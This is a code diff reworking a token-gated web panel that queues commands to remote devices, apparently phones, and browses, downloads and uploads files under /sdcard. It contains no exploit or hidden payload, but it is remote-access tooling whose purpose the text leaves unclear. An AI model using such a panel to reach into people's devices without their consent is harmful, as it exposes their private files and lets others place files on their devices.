+        const body = { name, args: parsed || {} };
+        if (target.deviceId) body.deviceId = target.deviceId;
+        if (target.email) body.email = target.email;
+        const response = await api('/op/enqueue', { method: 'POST', body: JSON.stringify(body) });
+        setOut(response);
+        for (let attempt = 0; attempt < 12; attempt++) {
+          await new Promise((resolve) => setTimeout(resolve, 2000));
+          try {
+            const result = await api('/op/result/' + encodeURIComponent(response.jobId));
+            setOut(result);
+            setStatus(name + (result.ok === false ? ' failed' : ' done'));
+            return result;
+          } catch (_) {}
+        }
+        setStatus('Queued — keep the app open so it can poll');
+        return response;
+      } finally { setLoading(false); }
+    }
+    function buildCmds() {
+      const grid = $('cmdGrid');
+      grid.replaceChildren();
+      for (const command of COMMANDS) {
+        const button = document.createElement('md-outlined-button');
+        button.textContent = command.label;
+        button.addEventListener('click', () => {
+          enqueue(command.name, command.args).then(() => showTab('result')).catch((error) => setStatus(String(error)));
+        });
+        grid.appendChild(button);
+      }
+    }
+    function joinPath(base, name) {
+      if (name === '..') {
+        if (base === '/' || base === '') return '/';
+        const parts = base.split('/').filter(Boolean);
+        parts.pop();
+        return '/' + parts.join('/') || '/';
+      }
+      if (name.startsWith('/')) return name;
+      return (base.endsWith('/') ? base : base + '/') + name;
+    }
+    function fmtSize(size) {
+      if (size == null) return '—';
+      if (size < 1024) return size + ' B';
+      if (size < 1024 * 1024) return (size / 1024).toFixed(1) + ' KB';
+      return (size / 1024 / 1024).toFixed(1) + ' MB';
+    }
+    async function fsList(path) {
+      cwd = path || cwd || '/sdcard';
+      setField('fsPath', cwd);
+      setStatus('Listing ' + cwd);
+      const result = await enqueue('fs_ls', { path: cwd });
+      const data = result && result.data ? result.data : result;
+      const entries = (data && data.entries) || [];
+      const list = $('fileList');
+      list.replaceChildren();
+      if (cwd !== '/' && cwd !== '') {
+        list.appendChild(listItem({
+          headline: '..',
+          supporting: 'Parent folder',
+          onClick: () => fsList(joinPath(cwd, '..')).catch((error) => setStatus(String(error))),
+        }));
+      }
+      if (!entries.length) {
+        list.appendChild(listItem({ headline: 'Empty folder', supporting: cwd }));
+      }
+      for (const entry of entries) {
+        const isDir = entry.type === 'dir';
+        const item = listItem({
+          headline: entry.name || '',
+          supporting: [entry.path || '', isDir ? 'Folder' : fmtSize(entry.size)].filter(Boolean).join(' · '),
+          onClick: () => { if (isDir) fsList(entry.path || joinPath(cwd, entry.name)).catch((error) => setStatus(String(error))); },
+        });
+        if (!isDir) {
+          const download = document.createElement('md-text-button');
+          download.textContent = 'Download';
+          download.slot = 'trailing';
+          download.addEventListener('click', async (event) => {
+            event.stopPropagation();
+            try {
+              setStatus('Downloading ' + entry.name);
+              const downloadResult = await enqueue('fs_download', { path: entry.path });
+              const payload = downloadResult.data || downloadResult;
+              if (payload && payload.b64) {
+                const link = document.createElement('a');
+                link.href = 'data:application/octet-stream;base64,' + payload.b64;
+                link.download = payload.name || entry.name || 'file.bin';
+                link.click();
+                setStatus('Downloaded ' + link.download);
+                showTab('result');
+              } else {
+                setOut(downloadResult);
+                showTab('result');
+              }
+            } catch (error) { setStatus(String(error)); }
+          });
+          item.appendChild(download);
+        }
+        list.appendChild(item);
+      }
+      $('fsHint').textContent = entries.length + ' items · ' + cwd;
+      showTab('files');
+    }
+    function arrayBufferToBase64(bytes) {
+      let binary = '';
+      const chunkSize = 0x8000;
+      for (let offset = 0; offset < bytes.length; offset += chunkSize) {
+        binary += String.fromCharCode.apply(null, bytes.subarray(offset, offset + chunkSize));
+      }
+      return btoa(binary);
+    }
+    async function fsUpload() {
+      const input = $('fsFile');
+      const file = input.files && input.files[0];
+      if (!file) { setStatus('Choose a file to upload'); return; }
+      if (file.size > 12 * 1024 * 1024) { setStatus('Max 12MB per upload'); return; }
+      setStatus('Reading ' + file.name);
+      const bytes = new Uint8Array(await file.arrayBuffer());
+      const dest = joinPath(cwd || '/sdcard', file.name);
+      setStatus('Uploading to ' + dest);
+      const result = await enqueue('fs_upload', { path: dest, b64: arrayBufferToBase64(bytes) });
       setOut(result);
-      setStatus(name + (result.ok===false ? ' failed' : ' done'));
-      return result;
-    } catch(_){}
-  }
-  setStatus('Queued — keep the app open so it can poll');
-  return res;
-}
-
-function buildCmds(){
-  const g = $('cmdGrid'); g.innerHTML='';
-  for (const c of COMMANDS){
-    const b = document.createElement('button');
-    b.textContent = c.label;
-    b.onclick = () => enqueue(c.name, c.args).then(() => showTab('result')).catch(e => setStatus(String(e)));
-    g.appendChild(b);
-  }
-}
-
-function joinPath(base, name){
-  if (name === '..'){
-    if (base === '/' || base === '') return '/';
-    const parts = base.split('/').filter(Boolean);
-    parts.pop();
-    return '/' + parts.join('/') || '/';
-  }
-  if (name.startsWith('/')) return name;
-  return (base.endsWith('/') ? base : base + '/') + name;
-}
-
-function fmtSize(n){
-  if (n == null) return '—';
-  if (n < 1024) return n + ' B';
-  if (n < 1024*1024) return (n/1024).toFixed(1) + ' KB';
-  return (n/1024/1024).toFixed(1) + ' MB';
-}
-
-async function fsList(path){
-  cwd = path || cwd || '/sdcard';
-  $('fsPath').value = cwd;
-  setStatus('Listing ' + cwd);
-  const result = await enqueue('fs_ls', { path: cwd });
-  const data = result && result.data ? result.data : result;
-  const entries = (data && data.entries) || [];
-  const body = $('fsBody');
-  body.innerHTML = '';
-  // parent row
-  if (cwd !== '/' && cwd !== ''){
-    const tr = document.createElement('tr');
-    tr.innerHTML = `<td>📁</td><td colspan="3" class="mono">..</td>`;
-    tr.onclick = () => fsList(joinPath(cwd, '..')).catch(e => setStatus(String(e)));
-    body.appendChild(tr);
-  }
-  if (!entries.length){
-    const tr = document.createElement('tr');
-    tr.innerHTML = `<td colspan="4" class="muted">Empty folder</td>`;
-    body.appendChild(tr);
-  }
-  for (const e of entries){
-    const tr = document.createElement('tr');
-    const isDir = e.type === 'dir';
-    tr.innerHTML = `<td>${isDir?'📁':'📄'}</td>
-      <td class="mono">${e.name||''}</td>
-      <td class="muted">${isDir?'—':fmtSize(e.size)}</td>
-      <td>${isDir?'':`<button class="ghost" data-dl="${e.path}">Download</button>`}</td>`;
-    tr.onclick = (ev) => {
-      if (ev.target && ev.target.dataset && ev.target.dataset.dl) return;
-      if (isDir) fsList(e.path || joinPath(cwd, e.name)).catch(err => setStatus(String(err)));
-    };
-    const btn = tr.querySelector('button[data-dl]');
-    if (btn){
-      btn.onclick = async (ev) => {
-        ev.stopPropagation();
-        try {
-          setStatus('Downloading ' + e.name);
-          const r = await enqueue('fs_download', { path: e.path });
-          const payload = r.data || r;
-          if (payload && payload.b64){
-            const a = document.createElement('a');
-            a.href = 'data:application/octet-stream;base64,' + payload.b64;
-            a.download = payload.name || e.name || 'file.bin';
-            a.click();
-            setStatus('Downloaded ' + a.download);
-            showTab('result');
-          } else {
-            setOut(r); showTab('result');
-          }
-        } catch(err){ setStatus(String(err)); }
-      };
+      showTab('result');
+      await fsList(cwd);
     }
-    body.appendChild(tr);
-  }
-  $('fsHint').textContent = entries.length + ' items · ' + cwd;
-  showTab('files');
-}
+    function unlock() {
+      token = fieldValue('tokenInput').trim();
+      if (!token) { $('gateErr').textContent = 'Token required'; return; }
+      $('gateErr').textContent = '';
+      $('gate').classList.add('hidden');
+      $('app').classList.remove('hidden');
+      $('appActions').hidden = false;
+      buildCmds();
+      loadOnline().catch((error) => setStatus(String(error)));
+    }
+    function lock() {
+      token = '';
+      selectedDeviceId = '';
+      $('gate').classList.remove('hidden');
+      $('app').classList.add('hidden');
+      $('appActions').hidden = true;
+      setField('tokenInput', '');
+      $('deviceList').replaceChildren();
+      $('fileList').replaceChildren();
+      setStatus('Ready');
+    }
 
-async function fsUpload(){
-  const file = $('fsFile').files && $('fsFile').files[0];
-  if (!file){ setStatus('Choose a file to upload'); return; }
-  if (file.size > 12*1024*1024){ setStatus('Max 12MB per upload'); return; }
-  setStatus('Reading ' + file.name);
-  const buf = await file.arrayBuffer();
-  const bytes = new Uint8Array(buf);
-  let binary = '';
-  for (let i=0;i<bytes.length;i++) binary += String.fromCharCode(bytes[i]);
-  const b64 = btoa(binary);
-  const dest = joinPath(cwd || '/sdcard', file.name);
-  setStatus('Uploading → ' + dest);
-  const r = await enqueue('fs_upload', { path: dest, b64 });
-  setOut(r);
-  showTab('result');
-  await fsList(cwd);
-}
-
-function unlock(){
-  token = $('tokenInput').value.trim();
-  if (!token){ $('gateErr').textContent = 'Token required'; return; }
-  sessionStorage.setItem('op_token', token);
-  $('gate').classList.add('hidden');
-  $('app').classList.remove('hidden');
-  buildCmds();
-  loadOnline().catch(e => setStatus(String(e)));
-}
-
-document.querySelectorAll('.tabs button').forEach(b => {
-  b.onclick = () => showTab(b.dataset.tab);
-});
-$('unlockBtn').onclick = unlock;
-$('tokenInput').addEventListener('keydown', e => { if (e.key === 'Enter') unlock(); });
-$('logoutBtn').onclick = () => { sessionStorage.removeItem('op_token'); location.reload(); };
-$('refreshBtn').onclick = () => loadUsers().catch(e => setStatus(String(e)));
-$('btnOnline').onclick = () => loadOnline().catch(e => setStatus(String(e)));
-$('btnUsers').onclick = () => loadUsers().catch(e => setStatus(String(e)));
-$('enqueueCustom').onclick = () => enqueue($('customName').value.trim()).then(()=>showTab('result')).catch(e => setStatus(String(e)));
-$('fsGo').onclick = () => fsList($('fsPath').value.trim() || '/sdcard').catch(e => setStatus(String(e)));
-$('fsRefresh').onclick = () => fsList(cwd || '/sdcard').catch(e => setStatus(String(e)));
-$('fsUp').onclick = () => fsList(joinPath(cwd || '/sdcard', '..')).catch(e => setStatus(String(e)));
-$('fsUploadBtn').onclick = () => fsUpload().catch(e => setStatus(String(e)));
-$('fsPath').addEventListener('keydown', e => { if (e.key === 'Enter') $('fsGo').click(); });
-
-function buildCmds(){
-  const g = $('cmdGrid'); g.innerHTML='';
-  for (const c of COMMANDS){
-    const b = document.createElement('button');
-    b.textContent = c.label;
-    b.onclick = () => enqueue(c.name, c.args).then(()=>showTab('result')).catch(e => setStatus(String(e)));
-    g.appendChild(b);
-  }
-}
-
-if (token){
-  $('gate').classList.add('hidden');
-  $('app').classList.remove('hidden');
-  buildCmds();
-  loadOnline().catch(e => setStatus(String(e)));
-}
-</script>
+    $('tabBtnOps').addEventListener('click', () => showTab('ops'));
+    $('tabBtnFiles').addEventListener('click', () => showTab('files'));
+    $('tabBtnResult').addEventListener('click', () => showTab('result'));
+    $('panelTabs').addEventListener('change', (event) => {
+      const active = event.target.activeTabIndex;
+      showTab(active === 1 ? 'files' : active === 2 ? 'result' : 'ops');
+    });
+    $('unlockBtn').addEventListener('click', unlock);
+    $('tokenInput').addEventListener('keydown', (event) => { if (event.key === 'Enter') unlock(); });
+    $('logoutBtn').addEventListener('click', lock);
+    $('refreshBtn').addEventListener('click', () => loadUsers().catch((error) => setStatus(String(error))));
+    $('btnOnline').addEventListener('click', () => loadOnline().catch((error) => setStatus(String(error))));
+    $('btnUsers').addEventListener('click', () => loadUsers().catch((error) => setStatus(String(error))));
+    $('enqueueCustom').addEventListener('click', () => {
+      const name = fieldValue('customName').trim();
+      if (!name) { setStatus('Enter a command name'); return; }
+      enqueue(name).then(() => showTab('result')).catch((error) => setStatus(String(error)));
+    });
+    $('fsGo').addEventListener('click', () => fsList(fieldValue('fsPath').trim() || '/sdcard').catch((error) => setStatus(String(error))));
+    $('fsRefresh').addEventListener('click', () => fsList(cwd || '/sdcard').catch((error) => setStatus(String(error))));
+    $('fsUp').addEventListener('click', () => fsList(joinPath(cwd || '/sdcard', '..')).catch((error) => setStatus(String(error))));
+    $('chooseFileBtn').addEventListener('click', () => $('fsFile').click());
+    $('fsFile').addEventListener('change', () => {
+      const file = $('fsFile').files && $('fsFile').files[0];
+      $('fsHint').textContent = file ? file.name + ' · ' + fmtSize(file.size) : 'Start path: /sdcard';
+    });
+    $('fsUploadBtn').addEventListener('click', () => fsUpload().catch((error) => setStatus(String(error))));
+    $('fsPath').addEventListener('keydown', (event) => { if (event.key === 'Enter') $('fsGo').click(); });
+    buildCmds();
+    showTab('ops');
+  </script>
 </body>
 </html>
